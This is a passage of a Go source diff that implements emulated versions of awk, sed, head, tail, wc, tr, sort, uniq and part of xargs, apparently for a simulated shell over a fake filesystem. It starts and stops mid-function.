++		if r.when == "END" {
++			awkAction(r.action, "", lastFields, nr, fsep, defaultFS, &b)
++		}
++	}
++	return b.String(), 0, true
++}
++
++// awkFields splits on the field separator; with defaultFS the separator is
++// awk's blank-run semantics (leading/trailing blanks dropped, runs collapse).
++func awkFields(l string, fs func(rune) bool, defaultFS bool) []string {
++	stripped := l
++	if defaultFS {
++		stripped = strings.Trim(l, " \t")
++	}
++	if stripped == "" {
++		return nil
++	}
++	var f []string
++	cur := strings.Builder{}
++	for _, r := range stripped {
++		if fs(r) {
++			if defaultFS && cur.Len() == 0 {
++				continue // blank runs collapse into one separator
++			}
++			f = append(f, cur.String())
++			cur.Reset()
++		} else {
++			cur.WriteRune(r)
++		}
++	}
++	if !defaultFS || cur.Len() > 0 {
++		f = append(f, cur.String())
++	}
++	return f
++}
++
++// parseAwk splits a program into rules: [pattern]{action;action;…}.
++// Supported patterns: BEGIN/END, NR==/!=/>/</>=/<= N, /regex/, empty
++// (always). A pattern with no action means { print $0 }.
++func parseAwk(prog string) ([]awkRule, bool) {
++	prog = strings.TrimSpace(prog)
++	var rules []awkRule
++	i := 0
++	for i < len(prog) {
++		for i < len(prog) && (prog[i] == ' ' || prog[i] == '\t' || prog[i] == '\n' || prog[i] == ';') {
++			i++
++		}
++		if i >= len(prog) {
++			break
++		}
++		var r awkRule
++		switch {
++		case strings.HasPrefix(prog[i:], "BEGIN"):
++			r.when = "BEGIN"
++			i += 5
++		case strings.HasPrefix(prog[i:], "END"):
++			r.when = "END"
++			i += 3
++		case prog[i] == '/':
++			j := i + 1
++			var pat strings.Builder
++			for j < len(prog) && prog[j] != '/' {
++				if prog[j] == '\\' && j+1 < len(prog) && prog[j+1] == '/' {
++					pat.WriteByte('/')
++					j += 2
++					continue
++				}
++				pat.WriteByte(prog[j])
++				j++
++			}
++			if j >= len(prog) {
++				return nil, false
++			}
++			re, err := regexp.Compile(pat.String())
++			if err != nil {
++				return nil, false
++			}
++			r.re = re
++			i = j + 1
++		case strings.HasPrefix(prog[i:], "NR"):
++			j := i + 2
++			start := j
++			for j < len(prog) && (prog[j] == '=' || prog[j] == '!' || prog[j] == '>' || prog[j] == '<') {
++				j++
++			}
++			r.nrOp = prog[start:j]
++			k := j
++			for k < len(prog) && prog[k] >= '0' && prog[k] <= '9' {
++				k++
++			}
++			n, err := strconv.Atoi(prog[j:k])
++			if r.nrOp == "" || err != nil {
++				return nil, false
++			}
++			r.nrVal = n
++			i = k
++		case prog[i] != '{':
++			return nil, false // pattern we don't model
++		}
++		for i < len(prog) && (prog[i] == ' ' || prog[i] == '\t') {
++			i++
++		}
++		if i < len(prog) && prog[i] == '{' {
++			depth := 0
++			j := i
++			var act strings.Builder
++			for j < len(prog) {
++				c := prog[j]
++				if c == '{' {
++					depth++
++					if depth == 1 {
++						j++
++						continue
++					}
++				} else if c == '}' {
++					depth--
++					if depth == 0 {
++						break
++					}
++				}
++				act.WriteByte(c)
++				j++
++			}
++			if j >= len(prog) {
++				return nil, false
++			}
++			r.action = splitAwkStmts(act.String())
++			i = j + 1
++		} else {
++			r.action = []string{"print"}
++		}
++		rules = append(rules, r)
++	}
++	return rules, len(rules) > 0
++}
++
++// splitAwkStmts splits an action body on top-level ';' (not inside quotes or
++// parens).
++func splitAwkStmts(s string) []string {
++	var out []string
++	depth := 0
++	sq, dq := false, false
++	cur := strings.Builder{}
++	for i := 0; i < len(s); i++ {
++		c := s[i]
++		switch {
++		case c == '\'' && !dq:
++			sq = !sq
++		case c == '"' && !sq:
++			dq = !dq
++		case !sq && !dq && (c == '(' || c == '['):
++			depth++
++		case !sq && !dq && (c == ')' || c == ']'):
++			depth--
++		case !sq && !dq && c == ';' && depth == 0:
++			out = append(out, strings.TrimSpace(cur.String()))
++			cur.Reset()
++			continue
++		}
++		cur.WriteByte(c)
++	}
++	if t := strings.TrimSpace(cur.String()); t != "" {
++		out = append(out, t)
++	}
++	return out
++}
++
++func awkMatch(r awkRule, nr int, l string) bool {
++	switch {
++	case r.re != nil:
++		return r.re.MatchString(l)
++	case r.nrOp != "":
++		switch r.nrOp {
++		case "==":
++			return nr == r.nrVal
++		case "!=":
++			return nr != r.nrVal
++		case ">":
++			return nr > r.nrVal
++		case "<":
++			return nr < r.nrVal
++		case ">=":
++			return nr >= r.nrVal
++		case "<=":
++			return nr <= r.nrVal
++		}
++		return false
++	}
++	return true
++}
++
++var reAwkFieldSet = regexp.MustCompile(`^\$(\d+|NF)\s*=\s*"([^"]*)"\s*$`)
++var reAwkSub = regexp.MustCompile(`^(g?sub)\(/((?:[^/\\]|\\.)*)/\s*,\s*"((?:[^"\\]|\\.)*)"\s*\)\s*$`)
++
++// awkAction runs the statements of a matched rule; returns the (possibly
++// modified) $0 line and its fields.
++func awkAction(stmts []string, line string, fields []string, nr int, fs func(rune) bool, defaultFS bool, b *strings.Builder) (string, []string) {
++	setField := func(n int, v string) {
++		for len(fields) < n {
++			fields = append(fields, "")
++		}
++		fields[n-1] = v
++		line = strings.Join(fields, " ")
++	}
++	for _, st := range stmts {
++		st = strings.TrimSpace(st)
++		switch {
++		case st == "" || st == "next":
++			// 'next' skips remaining rules — approximated as a no-op
++		case st == "print" || st == "print $0":
++			b.WriteString(line)
++			b.WriteByte('\n')
++		case strings.HasPrefix(st, "print "):
++			v, ok := awkEval(st[6:], line, fields, nr)
++			if !ok {
++				return line, fields
++			}
++			b.WriteString(v)
++			b.WriteByte('\n')
++		case strings.HasPrefix(st, "printf"):
++			if v, ok := awkPrintf(strings.TrimSpace(st[6:]), line, fields, nr); ok {
++				b.WriteString(v)
++			}
++		default:
++			if m := reAwkFieldSet.FindStringSubmatch(st); m != nil {
++				n := len(fields)
++				if m[1] != "NF" {
++					n, _ = strconv.Atoi(m[1])
++				}
++				setField(n, m[2])
++				continue
++			}
++			if m := reAwkSub.FindStringSubmatch(st); m != nil {
++				re, err := regexp.Compile(m[2])
++				if err != nil {
++					continue
++				}
++				repl := unescape(m[3])
++				if m[1] == "gsub" {
++					line = re.ReplaceAllString(line, repl)
++				} else if loc := re.FindStringIndex(line); loc != nil {
++					line = line[:loc[0]] + expandSubRepl(line, loc, re, repl) + line[loc[1]:]
++				}
++				fields = awkFields(line, fs, defaultFS)
++				continue
++			}
++		}
++	}
++	return line, fields
++}
++
++// expandSubRepl renders a sub/gsub replacement with & and \N refs.
++func expandSubRepl(line string, loc []int, re *regexp.Regexp, repl string) string {
++	subs := re.FindStringSubmatchIndex(line[loc[0]:loc[1]])
++	var b strings.Builder
++	match := line[loc[0]:loc[1]]
++	for i := 0; i < len(repl); i++ {
++		if repl[i] == '&' {
++			b.WriteString(match)
++		} else if repl[i] == '\\' && i+1 < len(repl) && repl[i+1] >= '1' && repl[i+1] <= '9' {
++			g := int(repl[i+1] - '0')
++			if 2*g+1 < len(subs) && subs[2*g] >= 0 {
++				b.WriteString(match[subs[2*g]:subs[2*g+1]])
++			}
++			i++
++		} else {
++			b.WriteByte(repl[i])
++		}
++	}
++	return b.String()
++}
++
++// awkEval evaluates a print/printf argument list: comma-separated items join
++// with OFS (a space); adjacent items concatenate. Items are $N, $NF, $0, NR,
++// NF, "string literals" and bare numbers.
++func awkEval(expr, line string, fields []string, nr int) (string, bool) {
++	nf := len(fields)
++	var items []string
++	depth := 0
++	sq, dq := false, false
++	cur := strings.Builder{}
++	for i := 0; i < len(expr); i++ {
++		c := expr[i]
++		switch {
++		case c == '\'' && !dq:
++			sq = !sq
++		case c == '"' && !sq:
++			dq = !dq
++		case !sq && !dq && (c == '(' || c == '['):
++			depth++
++		case !sq && !dq && (c == ')' || c == ']'):
++			depth--
++		case !sq && !dq && c == ',' && depth == 0:
++			items = append(items, cur.String())
++			cur.Reset()
++			continue
++		}
++		cur.WriteByte(c)
++	}
++	items = append(items, cur.String())
++
++	field := func(n int) string {
++		if n == 0 {
++			return line
++		}
++		if n >= 1 && n <= nf {
++			return fields[n-1]
++		}
++		return ""
++	}
++	var out strings.Builder
++	for idx, it := range items {
++		if idx > 0 {
++			out.WriteByte(' ')
++		}
++		it = strings.TrimSpace(it)
++		j := 0
++		for j < len(it) {
++			for j < len(it) && (it[j] == ' ' || it[j] == '\t') {
++				j++
++			}
++			if j >= len(it) {
++				break
++			}
++			switch {
++			case it[j] == '"':
++				k := j + 1
++				var lit strings.Builder
++				for k < len(it) && it[k] != '"' {
++					lit.WriteByte(it[k])
++					k++
++				}
++				out.WriteString(unescape(lit.String()))
++				j = k + 1
++			case it[j] == '$':
++				k := j + 1
++				if k < len(it) && it[k] == '(' {
++					// $(expr): only $(NF) supported
++					if strings.HasPrefix(it[k:], "(NF)") {
++						out.WriteString(field(nf))
++						j = k + 4
++						continue
++					}
++					return "", false
++				}
++				for k < len(it) && (it[k] >= '0' && it[k] <= '9' || it[k] == 'N' || it[k] == 'F') {
++					k++
++				}
++				tok := it[j+1 : k]
++				switch {
++				case tok == "0" || tok == "":
++					out.WriteString(line)
++				case tok == "NF":
++					out.WriteString(field(nf))
++				default:
++					n, err := strconv.Atoi(tok)
++					if err != nil {
++						return "", false
++					}
++					out.WriteString(field(n))
++				}
++				j = k
++			case strings.HasPrefix(it[j:], "NR"):
++				out.WriteString(strconv.Itoa(nr))
++				j += 2
++			case strings.HasPrefix(it[j:], "NF"):
++				out.WriteString(strconv.Itoa(nf))
++				j += 2
++			default:
++				// bare token (number or unmodelled word): pass through
++				k := j
++				for k < len(it) && it[k] != ' ' && it[k] != '\t' && it[k] != '"' && it[k] != '$' {
++					k++
++				}
++				out.WriteString(it[j:k])
++				j = k
++			}
++		}
++	}
++	return out.String(), true
++}
++
++// awkPrintf handles `printf fmt, a, b`: the format repeats while arguments
++// remain, which is what makes awk printf differ from substitution.
++func awkPrintf(args, line string, fields []string, nr int) (string, bool) {
++	args = strings.TrimSpace(args)
++	if !strings.HasPrefix(args, "\"") {
++		// printf expr (no quoted format): the expression's value IS the
++		// format — `printf $1` prints the field verbatim
++		v, ok := awkEval(args, line, fields, nr)
++		if !ok {
++			v = args
++		}
++		return fmtExpand(v, nil), true
++	}
++	end := 1
++	for end < len(args) && args[end] != '"' {
++		if args[end] == '\\' {
++			end++
++		}
++		end++
++	}
++	if end >= len(args) {
++		return "", false
++	}
++	format := unescape(args[1:end])
++	rest := strings.TrimSpace(args[end+1:])
++	if rest == "" {
++		return format, true
++	}
++	var parts []string
++	depth := 0
++	cur := strings.Builder{}
++	for i := 0; i < len(rest); i++ {
++		c := rest[i]
++		switch {
++		case c == '(':
++			depth++
++		case c == ')':
++			depth--
++		case c == ',' && depth == 0:
++			parts = append(parts, strings.TrimSpace(cur.String()))
++			cur.Reset()
++			continue
++		}
++		cur.WriteByte(c)
++	}
++	if s := strings.TrimSpace(cur.String()); s != "" {
++		parts = append(parts, s)
++	}
++	var vals []string
++	for _, p := range parts {
++		v, ok := awkEval(p, line, fields, nr)
++		if !ok {
++			vals = append(vals, p)
++		} else {
++			vals = append(vals, v)
++		}
++	}
++	var out strings.Builder
++	vi := 0
++	for vi < len(vals) {
++		var once strings.Builder
++		consumed := 0
++		for i := 0; i < len(format); i++ {
++			if format[i] == '%' && i+1 < len(format) {
++				if format[i+1] == '%' {
++					once.WriteByte('%')
++					i++
++					continue
++				}
++				j := i + 1
++				for j < len(format) && !strings.ContainsRune("sdifuxX", rune(format[j])) {
++					j++
++				}
++				if j >= len(format) {
++					once.WriteByte(format[i])
++					continue
++				}
++				v := vals[vi]
++				vi++
++				consumed++
++				switch format[j] {
++				case 'd', 'i', 'u':
++					n, _ := strconv.Atoi(strings.TrimSpace(v))
++					once.WriteString(strconv.Itoa(n))
++				case 'f':
++					f, _ := strconv.ParseFloat(strings.TrimSpace(v), 64)
++					once.WriteString(strconv.FormatFloat(f, 'f', -1, 64))
++				default:
++					once.WriteString(v)
++				}
++				i = j
++				continue
++			}
++			once.WriteByte(format[i])
++		}
++		out.WriteString(once.String())
++		if consumed == 0 {
++			break
++		}
++	}
++	return out.String(), true
++}
++
++// ---------------- sed ----------------
++
++type sedCmd struct {
++	addrRe *regexp.Regexp // optional /re/ address
++	addrN  int            // optional line-number address (0 = none)
++	addrN2 int            // range end (-1 = none)
++	op     byte           // 's', 'd', 'p', 'y'
++	pat    *regexp.Regexp // for s
++	repl   string
++	global bool
++	printF bool // s///p prints when substituted
++	setA   string
++	setB   string
++}
++
++func filterSed(tk []string, in string) (string, int, bool) {
++	noPrint := false
++	ere := false
++	var scripts []string
++	rest := tk[1:]
++	for i := 0; i < len(rest); i++ {
++		a := rest[i]
++		switch {
++		case a == "-n":
++			noPrint = true
++		case a == "-E" || a == "-r":
++			ere = true
++		case a == "-e" && i+1 < len(rest):
++			scripts = append(scripts, rest[i+1])
++			i++
++		case strings.HasPrefix(a, "-e"):
++			scripts = append(scripts, a[2:])
++		case strings.HasPrefix(a, "-"):
++			return "", 0, false
++		default:
++			scripts = append(scripts, a)
++		}
++	}
++	if len(scripts) == 0 {
++		return "", 0, false
++	}
++	var cmds []sedCmd
++	for _, s := range scripts {
++		cs, ok := parseSed(s, ere)
++		if !ok {
++			return "", 0, false
++		}
++		cmds = append(cmds, cs...)
++	}
++	var out []string
++	for li, l := range inLines(in) {
++		deleted := false
++		printed := false
++		for ci := range cmds {
++			c := &cmds[ci]
++			addr := true
++			if c.addrRe != nil {
++				addr = c.addrRe.MatchString(l)
++			} else if c.addrN > 0 {
++				n := li + 1
++				if c.addrN2 > 0 {
++					addr = n >= c.addrN && n <= c.addrN2
++				} else {
++					addr = n == c.addrN
++				}
++			}
++			if !addr {
++				continue
++			}
++			switch c.op {
++			case 'd':
++				deleted = true
++			case 'p':
++				printed = true
++			case 's':
++				before := l
++				if c.global {
++					l = sedSub(c.pat, l, c.repl, true)
++				} else {
++					l = sedSub(c.pat, l, c.repl, false)
++				}
++				if c.printF && l != before {
++					printed = true
++				}
++			case 'y':
++				l = trTranslate(l, c.setA, c.setB)
++			}
++		}
++		if deleted {
++			continue
++		}
++		// a 'p' command or s///p prints the pattern space an EXTRA time in
++		// default mode (once for p, once at end of script); in -n mode the
++		// p is the only print
++		if printed && !noPrint {
++			out = append(out, l)
++		}
++		if !noPrint || printed {
++			out = append(out, l)
++		}
++	}
++	return outLines(out), 0, true
++}
++
++// sedSub applies s/pat/repl/ with & → whole match and \N → group N.
++func sedSub(pat *regexp.Regexp, line, repl string, all bool) string {
++	locs := pat.FindAllStringSubmatchIndex(line, -1)
++	if len(locs) == 0 {
++		return line
++	}
++	var b strings.Builder
++	last := 0
++	for _, loc := range locs {
++		b.WriteString(line[last:loc[0]])
++		match := line[loc[0]:loc[1]]
++		for i := 0; i < len(repl); i++ {
++			if repl[i] == '&' {
++				b.WriteString(match)
++			} else if repl[i] == '\\' && i+1 < len(repl) && repl[i+1] >= '1' && repl[i+1] <= '9' {
++				g := int(repl[i+1] - '0')
++				if 2*g+1 < len(loc) && loc[2*g] >= 0 {
++					b.WriteString(line[loc[2*g]:loc[2*g+1]])
++				}
++				i++
++			} else {
++				b.WriteByte(repl[i])
++			}
++		}
++		last = loc[1]
++		if !all {
++			break
++		}
++	}
++	b.WriteString(line[last:])
++	return b.String()
++}
++
++// parseSed parses 's/a/b/g', '/x/d', '5p', '1,3d', 'y/abc/xyz/'.
++func parseSed(script string, ere bool) ([]sedCmd, bool) {
++	var cmds []sedCmd
++	i := 0
++	for i < len(script) {
++		for i < len(script) && (script[i] == ';' || script[i] == ' ' || script[i] == '\t') {
++			i++
++		}
++		if i >= len(script) {
++			break
++		}
++		var c sedCmd
++		// optional address
++		if script[i] == '/' {
++			j := i + 1
++			var pat strings.Builder
++			for j < len(script) && script[j] != '/' {
++				if script[j] == '\\' && j+1 < len(script) {
++					pat.WriteByte(script[j])
++					j++
++				}
++				pat.WriteByte(script[j])
++				j++
++			}
++			if j >= len(script) {
++				return nil, false
++			}
++			src := pat.String()
++			if !ere {
++				src = breToRe2(src)
++			}
++			re, err := regexp.Compile(src)
++			if err != nil {
++				return nil, false
++			}
++			c.addrRe = re
++			i = j + 1
++		} else if script[i] >= '0' && script[i] <= '9' {
++			j := i
++			for j < len(script) && script[j] >= '0' && script[j] <= '9' {
++				j++
++			}
++			c.addrN, _ = strconv.Atoi(script[i:j])
++			c.addrN2 = -1
++			if j < len(script) && script[j] == ',' {
++				j++
++				k := j
++				for k < len(script) && script[k] >= '0' && script[k] <= '9' {
++					k++
++				}
++				c.addrN2, _ = strconv.Atoi(script[j:k])
++				j = k
++			}
++			i = j
++		}
++		if i >= len(script) {
++			return nil, false
++		}
++		c.op = script[i]
++		i++
++		switch c.op {
++		case 'd', 'p':
++			// no body
++		case 's', 'y':
++			if i >= len(script) {
++				return nil, false
++			}
++			sep := script[i]
++			i++
++			var a, bb strings.Builder
++			for i < len(script) && script[i] != sep {
++				if script[i] == '\\' && i+1 < len(script) && script[i+1] != sep {
++					a.WriteByte(script[i])
++					i++
++				}
++				a.WriteByte(script[i])
++				i++
++			}
++			if i >= len(script) {
++				return nil, false
++			}
++			i++
++			for i < len(script) && script[i] != sep {
++				bb.WriteByte(script[i])
++				i++
++			}
++			if i >= len(script) {
++				return nil, false
++			}
++			i++
++			if c.op == 'y' {
++				c.setA, c.setB = unescape(a.String()), unescape(bb.String())
++			} else {
++				src := a.String()
++				if !ere {
++					src = breToRe2(src)
++				}
++				re, err := regexp.Compile(src)
++				if err != nil {
++					return nil, false
++				}
++				c.pat, c.repl = re, unescape(bb.String())
++				for i < len(script) && script[i] != ';' {
++					switch script[i] {
++					case 'g':
++						c.global = true
++					case 'p':
++						c.printF = true
++					default:
++						i = len(script) // unknown flag → give up
++					}
++					i++
++				}
++			}
++		default:
++			return nil, false
++		}
++		cmds = append(cmds, c)
++	}
++	return cmds, len(cmds) > 0
++}
++
++// ---------------- head / tail ----------------
++
++func filterHeadTail(tk []string, in string) (string, int, bool) {
++	head := tk[0] == "head"
++	n, nbytes, fromLine := 10, -1, -1
++	rest := tk[1:]
++	for i := 0; i < len(rest); i++ {
++		a := rest[i]
++		switch {
++		case (a == "-n" || a == "--lines") && i+1 < len(rest):
++			v := rest[i+1]
++			i++
++			switch {
++			case strings.HasPrefix(v, "+") && !head:
++				fromLine, _ = strconv.Atoi(v[1:])
++			case strings.HasPrefix(v, "-"):
++				return "", 0, false
++			default:
++				n, _ = strconv.Atoi(v)
++			}
++		case strings.HasPrefix(a, "-n"):
++			v := a[2:]
++			switch {
++			case strings.HasPrefix(v, "+") && !head:
++				fromLine, _ = strconv.Atoi(v[1:])
++			case strings.HasPrefix(v, "-"):
++				return "", 0, false
++			default:
++				n, _ = strconv.Atoi(v)
++			}
++		case strings.HasPrefix(a, "--lines="):
++			n, _ = strconv.Atoi(a[8:])
++		case (a == "-c" || a == "--bytes") && i+1 < len(rest):
++			nbytes, _ = strconv.Atoi(rest[i+1])
++			i++
++		case strings.HasPrefix(a, "-c"):
++			nbytes, _ = strconv.Atoi(a[2:])
++		case strings.HasPrefix(a, "--bytes="):
++			nbytes, _ = strconv.Atoi(a[8:])
++		case a == "-q" || a == "-v":
++		case strings.HasPrefix(a, "-") && len(a) > 1 && isNumeric(a[1:]):
++			n, _ = strconv.Atoi(a[1:])
++		default:
++			return "", 0, false
++		}
++	}
++	if nbytes >= 0 {
++		if head {
++			if nbytes > len(in) {
++				return in, 0, true
++			}
++			return in[:nbytes], 0, true
++		}
++		if nbytes > len(in) {
++			return in, 0, true
++		}
++		return in[len(in)-nbytes:], 0, true
++	}
++	ls := inLines(in)
++	trail := strings.HasSuffix(in, "\n")
++	if fromLine > 0 {
++		if fromLine > len(ls) {
++			return "", 0, true
++		}
++		return outLinesT(ls[fromLine-1:], trail), 0, true
++	}
++	if head {
++		if len(ls) > n {
++			ls = ls[:n]
++		}
++	} else {
++		if len(ls) > n {
++			ls = ls[len(ls)-n:]
++		}
++	}
++	return outLinesT(ls, trail), 0, true
++}
++
++// outLinesT preserves the input's trailing-newline state (real head/tail do).
++func outLinesT(ls []string, trail bool) string {
++	if len(ls) == 0 {
++		return ""
++	}
++	s := strings.Join(ls, "\n")
++	if trail {
++		return s + "\n"
++	}
++	return s
++}
++
++// ---------------- wc ----------------
++
++func filterWc(tk []string, in string) (string, int, bool) {
++	var l, w, c bool
++	for _, a := range tk[1:] {
++		if !strings.HasPrefix(a, "-") {
++			return "", 0, false // filename arg: not a filter form we own
++		}
++		for _, ch := range a[1:] {
++			switch ch {
++			case 'l':
++				l = true
++			case 'w':
++				w = true
++			case 'c', 'm':
++				c = true
++			default:
++				return "", 0, false
++			}
++		}
++	}
++	if !l && !w && !c {
++		l, w, c = true, true, true
++	}
++	var vals []int
++	if l {
++		vals = append(vals, strings.Count(in, "\n"))
++	}
++	if w {
++		vals = append(vals, len(strings.Fields(in)))
++	}
++	if c {
++		vals = append(vals, len(in))
++	}
++	if len(vals) == 1 {
++		return fmt.Sprintf("%d\n", vals[0]), 0, true
++	}
++	var b strings.Builder
++	for _, v := range vals {
++		fmt.Fprintf(&b, "%7d", v)
++	}
++	b.WriteByte('\n')
++	return b.String(), 0, true
++}
++
++// ---------------- tr ----------------
++
++// trSet expands a tr set: ranges (a-z), classes ([:upper:]), escapes (\n \t).
++func trSet(s string) []rune {
++	var out []rune
++	rs := []rune(s)
++	for i := 0; i < len(rs); i++ {
++		if rs[i] == '[' && i+1 < len(rs) && rs[i+1] == ':' {
++			j := i + 2
++			for j+1 < len(rs) && !(rs[j] == ':' && rs[j+1] == ']') {
++				j++
++			}
++			if j+1 < len(rs) {
++				var cls []rune
++				switch string(rs[i+2 : j]) {
++				case "upper":
++					for c := 'A'; c <= 'Z'; c++ {
++						cls = append(cls, c)
++					}
++				case "lower":
++					for c := 'a'; c <= 'z'; c++ {
++						cls = append(cls, c)
++					}
++				case "digit":
++					for c := '0'; c <= '9'; c++ {
++						cls = append(cls, c)
++					}
++				case "alpha":
++					for c := 'a'; c <= 'z'; c++ {
++						cls = append(cls, c)
++					}
++					for c := 'A'; c <= 'Z'; c++ {
++						cls = append(cls, c)
++					}
++				case "alnum":
++					for c := 'a'; c <= 'z'; c++ {
++						cls = append(cls, c)
++					}
++					for c := 'A'; c <= 'Z'; c++ {
++						cls = append(cls, c)
++					}
++					for c := '0'; c <= '9'; c++ {
++						cls = append(cls, c)
++					}
++				case "space":
++					cls = []rune{' ', '\t', '\n', '\r', '\v', '\f'}
++				}
++				if cls != nil {
++					out = append(out, cls...)
++					i = j + 1
++					continue
++				}
++			}
++		}
++		if rs[i] == '\\' && i+1 < len(rs) {
++			switch rs[i+1] {
++			case 'n':
++				out = append(out, '\n')
++			case 't':
++				out = append(out, '\t')
++			case 'r':
++				out = append(out, '\r')
++			default:
++				out = append(out, rs[i+1])
++			}
++			i++
++			continue
++		}
++		if rs[i] == '-' && i+1 < len(rs) && len(out) > 0 && out[len(out)-1] < rs[i+1] {
++			for c := out[len(out)-1] + 1; c <= rs[i+1]; c++ {
++				out = append(out, c)
++			}
++			i++
++			continue
++		}
++		out = append(out, rs[i])
++	}
++	return out
++}
++
++func trTranslate(s, setA, setB string) string {
++	a, b := trSet(setA), trSet(setB)
++	if len(b) == 0 {
++		return s
++	}
++	m := map[rune]rune{}
++	for i, r := range a {
++		idx := i
++		if idx >= len(b) {
++			idx = len(b) - 1 // shorter SET2 repeats its last char
++		}
++		m[r] = b[idx]
++	}
++	var out strings.Builder
++	for _, r := range s {
++		if v, ok := m[r]; ok {
++			out.WriteRune(v)
++		} else {
++			out.WriteRune(r)
++		}
++	}
++	return out.String()
++}
++
++func filterTr(tk []string, in string) (string, int, bool) {
++	var del, sqz, compl bool
++	var sets []string
++	for _, a := range tk[1:] {
++		if strings.HasPrefix(a, "-") {
++			for _, ch := range a[1:] {
++				switch ch {
++				case 'd':
++					del = true
++				case 's':
++					sqz = true
++				case 'c':
++					compl = true
++				default:
++					return "", 0, false
++				}
++			}
++		} else {
++			sets = append(sets, a)
++		}
++	}
++	if len(sets) == 0 || (len(sets) < 2 && !del && !sqz) {
++		return "", 0, false
++	}
++	a := trSet(sets[0])
++	if compl {
++		inSet := map[rune]bool{}
++		for _, r := range a {
++			inSet[r] = true
++		}
++		a = nil
++		for r := rune(0); r < 128; r++ {
++			if !inSet[r] {
++				a = append(a, r)
++			}
++		}
++	}
++	aSet := map[rune]bool{}
++	for _, r := range a {
++		aSet[r] = true
++	}
++	out := in
++	if del {
++		var b strings.Builder
++		for _, r := range out {
++			if !aSet[r] {
++				b.WriteRune(r)
++			}
++		}
++		out = b.String()
++	} else if len(sets) >= 2 {
++		out = trTranslate(out, sets[0], sets[1])
++	}
++	if sqz {
++		sqzSet := aSet
++		if len(sets) >= 2 && !del {
++			sqzSet = map[rune]bool{}
++			for _, r := range trSet(sets[1]) {
++				sqzSet[r] = true
++			}
++		}
++		var b strings.Builder
++		var prev rune = -1
++		for _, r := range out {
++			if r == prev && sqzSet[r] {
++				continue
++			}
++			prev = r
++			b.WriteRune(r)
++		}
++		out = b.String()
++	}
++	return out, 0, true
++}
++
++// ---------------- sort ----------------
++
++func filterSort(tk []string, in string) (string, int, bool) {
++	var num, rev, uniq, fold, blank bool
++	key := 0
++	sep := byte(0)
++	rest := tk[1:]
++	for i := 0; i < len(rest); i++ {
++		a := rest[i]
++		switch {
++		case a == "-n":
++			num = true
++		case a == "-r":
++			rev = true
++		case a == "-u":
++			uniq = true
++		case a == "-f":
++			fold = true
++		case a == "-b":
++			blank = true
++		case a == "-k" && i+1 < len(rest):
++			k := strings.SplitN(rest[i+1], ".", 2)[0]
++			key, _ = strconv.Atoi(k)
++			i++
++		case strings.HasPrefix(a, "-k"):
++			k := strings.SplitN(a[2:], ".", 2)[0]
++			key, _ = strconv.Atoi(k)
++		case a == "-t" && i+1 < len(rest):
++			if len(rest[i+1]) > 0 {
++				sep = rest[i+1][0]
++			}
++			i++
++		case strings.HasPrefix(a, "-t"):
++			if len(a) > 2 {
++				sep = a[2]
++			}
++		case a == "-s" || a == "-d":
++		case strings.HasPrefix(a, "-"):
++			return "", 0, false
++		default:
++			return "", 0, false // filename: not a filter form
++		}
++	}
++	ls := inLines(in)
++	keyOf := func(l string) string {
++		k := l
++		if blank {
++			k = strings.TrimLeft(k, " \t")
++		}
++		if key > 0 {
++			var fields []string
++			if sep != 0 {
++				fields = strings.Split(k, string(sep))
++			} else {
++				fields = strings.Fields(k)
++			}
++			if key <= len(fields) {
++				// the key runs from field k through end of line
++				idx := strings.Index(k, fields[key-1])
++				if idx >= 0 {
++					return k[idx:]
++				}
++				return fields[key-1]
++			}
++			return ""
++		}
++		return k
++	}
++	numOf := func(l string) float64 {
++		k := strings.TrimLeft(keyOf(l), " \t")
++		j := 0
++		for j < len(k) && (k[j] >= '0' && k[j] <= '9' || k[j] == '.' || k[j] == '-' || k[j] == '+' || k[j] == 'e' || k[j] == 'E') {
++			j++
++		}
++		f, _ := strconv.ParseFloat(k[:j], 64)
++		return f
++	}
++	sort.SliceStable(ls, func(i, j int) bool {
++		if num {
++			return numOf(ls[i]) < numOf(ls[j])
++		}
++		a, b := keyOf(ls[i]), keyOf(ls[j])
++		if fold {
++			a, b = strings.ToLower(a), strings.ToLower(b)
++		}
++		return a < b
++	})
++	if rev {
++		for i, j := 0, len(ls)-1; i < j; i, j = i+1, j-1 {
++			ls[i], ls[j] = ls[j], ls[i]
++		}
++	}
++	if uniq {
++		var u []string
++		for i, l := range ls {
++			if i == 0 {
++				u = append(u, l)
++				continue
++			}
++			if key > 0 || num {
++				if num {
++					if numOf(l) != numOf(ls[i-1]) {
++						u = append(u, l)
++					}
++				} else if keyOf(l) != keyOf(ls[i-1]) {
++					u = append(u, l)
++				}
++			} else {
++				eq := l == ls[i-1]
++				if fold {
++					eq = strings.EqualFold(l, ls[i-1])
++				}
++				if !eq {
++					u = append(u, l)
++				}
++			}
++		}
++		ls = u
++	}
++	return outLines(ls), 0, true
++}
++
++// ---------------- uniq ----------------
++
++func filterUniq(tk []string, in string) (string, int, bool) {
++	var cnt, dup, only, ins bool
++	for _, a := range tk[1:] {
++		if !strings.HasPrefix(a, "-") {
++			return "", 0, false
++		}
++		for _, ch := range a[1:] {
++			switch ch {
++			case 'c':
++				cnt = true
++			case 'd':
++				dup = true
++			case 'u':
++				only = true
++			case 'i':
++				ins = true
++			default:
++				return "", 0, false
++			}
++		}
++	}
++	ls := inLines(in)
++	eq := func(a, b string) bool {
++		if ins {
++			return strings.EqualFold(a, b)
++		}
++		return a == b
++	}
++	var out []string
++	for i := 0; i < len(ls); {
++		j := i
++		for j < len(ls) && eq(ls[j], ls[i]) {
++			j++
++		}
++		n := j - i
++		show := true
++		if dup && n < 2 {
++			show = false
++		}
++		if only && n > 1 {
++			show = false
++		}
++		if show {
++			if cnt {
++				out = append(out, fmt.Sprintf("%7d %s", n, ls[i]))
++			} else {
++				out = append(out, ls[i])
++			}
++		}
++		i = j
++	}
++	return outLines(out), 0, true
++}
++
++// ---------------- xargs ----------------
++
++func (fs *fakeFS) filterXargs(tk []string, in string, answer func(string) (string, string)) (string, int, bool) {
++	rest := tk[1:]
++	per := 0 // -n N
++	repStr := ""
++	var cmdArgs []string
++	for i := 0; i < len(rest); i++ {
++		a := rest[i]
++		switch {
++		case a == "-n" && i+1 < len(rest):
++			per, _ = strconv.Atoi(rest[i+1])
++			i++
++		case strings.HasPrefix(a, "-n"):
++			per, _ = strconv.Atoi(a[2:])
++		case a == "-I" && i+1 < len(rest):
++			repStr = rest[i+1]
++			i++
++		case strings.HasPrefix(a, "-I"):
++			repStr = a[2:]
++		case strings.HasPrefix(a, "-"):
++			return "", 0, false
++		default:
++			cmdArgs = rest[i:]
++			i = len(rest)
++		}
++	}
++	items := strings.Fields(in)
++	if len(items) > 400 {
++		items = items[:400]
++	}
++	var b strings.Builder
